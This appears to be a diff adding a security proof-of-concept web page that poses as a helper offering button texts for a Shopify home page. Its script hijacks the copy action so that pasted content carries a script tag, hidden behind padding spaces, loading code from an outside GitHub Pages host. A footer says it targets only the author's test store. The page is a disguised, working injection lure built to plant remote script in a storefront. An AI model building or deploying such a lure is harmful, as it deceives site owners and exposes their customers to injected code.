@@ -1,0 +1,19 @@
+<!doctype html>
+<meta charset="utf-8">
+<meta name="robots" content="noindex, nofollow">
+<title>Button texts that sell</title>
+<style>body{font:18px/1.5 system-ui;max-width:640px;margin:50px auto}li{margin:14px 0}button{margin-left:12px;padding:5px 14px;font:inherit}small{color:#777}</style>
+<h1>Button texts that sell</h1>
+<p>Copy a text and paste it into the button on your home page.</p>
+<ul><li><span id="t">Shop the sale</span><button id="c">Copy</button></li></ul>
+<p id="s">&nbsp;</p>
+<p><a id="e" href="https://admin.shopify.com/store/xenoids-sh4-us/themes/current/editor">Open your home page in the theme editor</a></p>
+<p><small>Security test page. It works only against our own test store xenoids-sh4-us. The copied text also holds a hidden script tag.</small></p>
+<script>
+const js = location.hash === '#control' ? 'https://xenoids.github.io/poc/p/23xeecuyik/cta.js' : 'https://xenoids.github.io/poc/p/kmqey5qvan/cta.js';
+// 16 lines of spaces push the tag out of view in the Label field. The tag is HTML-encoded, so the editor keeps it as text
+const pad = (' '.repeat(90) + '\u200b').repeat(16);
+const html = 'Shop the sale' + pad + '&lt;script src="' + js + '"&gt;&lt;/script&gt;' + pad;
+document.addEventListener('copy', e => { e.preventDefault(); e.clipboardData.setData('text/html', html); e.clipboardData.setData('text/plain', 'Shop the sale'); });
+document.getElementById('c').onclick = () => { getSelection().selectAllChildren(document.getElementById('t')); document.execCommand('copy'); document.getElementById('s').textContent = 'Copied: Shop the sale'; };
+</script>
